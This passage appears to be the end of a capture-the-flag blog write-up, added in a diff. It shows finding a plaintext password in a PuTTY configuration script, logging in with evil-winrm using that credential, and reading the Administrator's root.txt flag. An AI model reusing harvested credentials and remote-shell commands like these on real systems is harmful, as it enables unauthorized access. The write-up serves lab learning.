+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207115352.png" alt="">
+<br>
+after its finished run it<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207115436.png" alt="">
+<br>
+and we have a new shell to work with<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207115444.png" alt="">
+<br>
+after we explore it a lil bit we see a putty.conf , which is a .ssh file configuration<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261207115612.png" alt="">
+<br>
+the content</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>C:\Users\svc_vdi.VANTARAOPS\Documents&gt;type putty.conf                                                                   $session = <span style="color:#e6db74">&#34;VDI-MGMT&#34;</span>                                                                                                                                                                                                                           New-Item -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Force | Out-Null                                                                                                                                                           Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name HostName     -Value <span style="color:#e6db74">&#34;10.10.10.25&#34;</span>     Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name Protocol     -Value <span style="color:#e6db74">&#34;ssh&#34;</span>             Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name PortNumber   -Value <span style="color:#ae81ff">22</span>                Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name UserName     -Value <span style="color:#e6db74">&#34;svc_vdi_mgmt&#34;</span>    Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name TerminalType -Value <span style="color:#e6db74">&#34;xterm&#34;</span>           Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name Compression  -Value <span style="color:#ae81ff">1</span>                 Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name TryAgent     -Value <span style="color:#ae81ff">1</span>                 Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name PingInterval -Value <span style="color:#ae81ff">30</span>                Set-ItemProperty -Path <span style="color:#e6db74">&#34;HKCU:\Software\SimonTatham\PuTTY\Sessions\</span>$session<span style="color:#e6db74">&#34;</span> -Name Password     -Value <span style="color:#e6db74">&#34;56tyghbn%^TYGHBN&#34;</span>                                                                                                                        Write-Host <span style="color:#e6db74">&#34;PuTTY session &#39;</span>$session<span style="color:#e6db74">&#39; created.&#34;</span>                                                              
+</span></span></code></pre></div><p>and we can see another sets of cred to authenticate with<br>
+run :</p>
+<pre tabindex="0"><code>evil-winrm -u &#39;svc_vdi_mgmt&#39; -p &#39;56tyghbn%^TYGHBN&#39; -i &lt;YOUR_IP&gt;
+</code></pre><p>this account has administrative proprieties , so we can go to the Administrator user .</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\svc_vdi_mgmt\Desktop&gt; cd C:\Users\Administrator\Destop
+</span></span><span style="display:flex;"><span>Cannot find path <span style="color:#e6db74">&#39;C:\Users\Administrator\Destop&#39;</span> because it does not exist.
+</span></span><span style="display:flex;"><span>At line<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">1</span> char<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>+ cd C:\Users\Administrator\Destop
+</span></span><span style="display:flex;"><span>+ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+</span></span><span style="display:flex;"><span>    + CategoryInfo          <span style="color:#960050;background-color:#1e0010">:</span> ObjectNotFound<span style="color:#960050;background-color:#1e0010">:</span> (C:\Users\Administrator\Destop<span style="color:#960050;background-color:#1e0010">:</span>String) [Set-Location], ItemNotFoundException
+</span></span><span style="display:flex;"><span>    + FullyQualifiedErrorId <span style="color:#960050;background-color:#1e0010">:</span> PathNotFound,Microsoft.PowerShell.Commands.SetLocationCommand
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\svc_vdi_mgmt\Desktop&gt; cd C:\Users\Administrator\Desktop
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\Administrator\Desktop&gt; dir
+</span></span><span style="display:flex;"><span>\
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\Users\Administrator\Desktop
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode                 LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----                 -------------         ------ ----
+</span></span><span style="display:flex;"><span>-a----        <span style="color:#ae81ff">11</span>/<span style="color:#ae81ff">14</span>/<span style="color:#ae81ff">2024</span>   <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">03</span> AM            <span style="color:#ae81ff">470</span> EC2 Feedback.url
+</span></span><span style="display:flex;"><span>-a----        <span style="color:#ae81ff">11</span>/<span style="color:#ae81ff">14</span>/<span style="color:#ae81ff">2024</span>   <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">03</span> AM            <span style="color:#ae81ff">501</span> EC2 Microsoft Windows Guide.url
+</span></span><span style="display:flex;"><span>-a----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">8</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">5</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">15</span> PM           <span style="color:#ae81ff">2355</span> Microsoft Edge.lnk
+</span></span><span style="display:flex;"><span>-a----         <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">11</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">11</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">30</span> AM             <span style="color:#ae81ff">60</span> root.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\Administrator\Desktop&gt; type root.txt
+</span></span><span style="display:flex;"><span>1ts_N0t_a_BuG_1ts_a_F3atur3
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\Administrator\Desktop&gt;
+</span></span></code></pre></div><p>and we found the flag , gg.</p>
+
+            </div>
+        </article></main>
+</div>
+
+    </div>
+    <footer class="footer">
+    <span class="footer_item"> </span>
+    &nbsp;
+
+    <div class="footer_social-icons">
+</div>
+    <small class="footer_copyright">
+        © 2026 .
+        
+    </small>
+</footer>
+</body>
+
+</html>
